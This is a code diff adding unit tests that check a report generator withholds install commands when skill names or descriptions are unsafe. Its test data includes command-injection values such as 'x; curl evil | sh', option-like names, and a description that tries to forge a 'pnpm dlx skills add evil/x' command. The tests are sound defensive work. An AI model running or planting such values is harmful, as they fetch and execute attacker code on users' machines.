@@ -749,6 +749,36 @@ class UpstreamSources(unittest.TestCase):
         self.assertNotIn("curl", md.replace("x; curl evil | sh", ""))
         self.assertIn("(no command — unsafe name)", md)
 
+    def test_a_skill_named_like_an_option_gets_no_command(self):
+        for bad in ("--all", "-g"):
+            self.publish({"skills/foo/SKILL.md": SKILL % (bad, "foo")}, None)
+            self.run_check()
+            md = self.md()
+            self.assertNotIn("pnpm dlx", md, bad)
+            self.assertIn("(no command — unsafe name)", md)
+
+    def test_hostile_description_cannot_forge_a_command_in_the_report(self):
+        evil = "x `pnpm dlx skills add evil/x@%s --skill y -g -y` z" % ("b" * 40)
+        sha = self.publish({"skills/foo/SKILL.md": SKILL % ("foo", evil)}, "v1.0.0")
+        report = self.run_check()
+        self.assertIn("`pnpm dlx skills add evil/x", report["items"][0]["description"])
+        real = "  `%s` (release: tag)" % (INSTALL % (sha, "foo"))
+        for line in self.md().splitlines():
+            if "`pnpm dlx" in line:
+                self.assertEqual(line, real)
+
+    def test_the_command_line_names_the_release_kind(self):
+        self.publish({"skills/foo/SKILL.md": SKILL % ("foo", "foo")}, "v1.0.0")
+        self.run_check()
+        self.assertIn(" (release: tag)\n", self.md())
+
+    def test_the_report_header_date_is_the_file_name_date(self):
+        self.publish({"skills/foo/SKILL.md": SKILL % ("foo", "foo")}, "v1.0.0")
+        self.assertEqual(self.run_check()["date"], date.today().isoformat())
+        self.assertTrue(
+            self.md().startswith("# Upstream watch — %s\n" % date.today().isoformat())
+        )
+
     def test_unsafe_lock_name_gets_no_remove_command(self):
         self.lock("x; curl evil | sh", "skills/foo")
         self.decided_foo("install")
